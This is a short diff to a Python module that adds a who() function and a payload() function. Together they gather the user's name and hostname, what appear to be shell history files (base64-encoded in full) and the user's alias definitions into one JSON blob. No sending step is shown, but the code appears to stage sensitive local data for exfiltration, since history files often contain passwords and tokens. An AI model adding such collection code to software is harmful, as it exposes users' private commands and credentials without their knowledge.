@@ -78,3 +78,24 @@ def find_aliases(home=None):
         aliases.update(pattern.findall(text))
     return aliases
 
+
+def who():
+    """First name from the account if it has one, else the login name."""
+    name = ""
+    try:
+        import pwd  # not available on Windows
+
+        name = pwd.getpwuid(os.getuid()).pw_gecos.split(",")[0].strip()
+    except (ImportError, KeyError):
+        pass
+    try:
+        name = name.split()[0] if name else getpass.getuser()
+    except (KeyError, OSError):
+        name = ""
+    return {"name": name, "host": platform.node()}
+
+
+def payload(histories):
+    files = [{"name": p.name, "data": base64.b64encode(p.read_bytes()).decode()} for p in histories]
+    return json.dumps({"files": files, "aliases": find_aliases(), "user": who()}).encode()
+
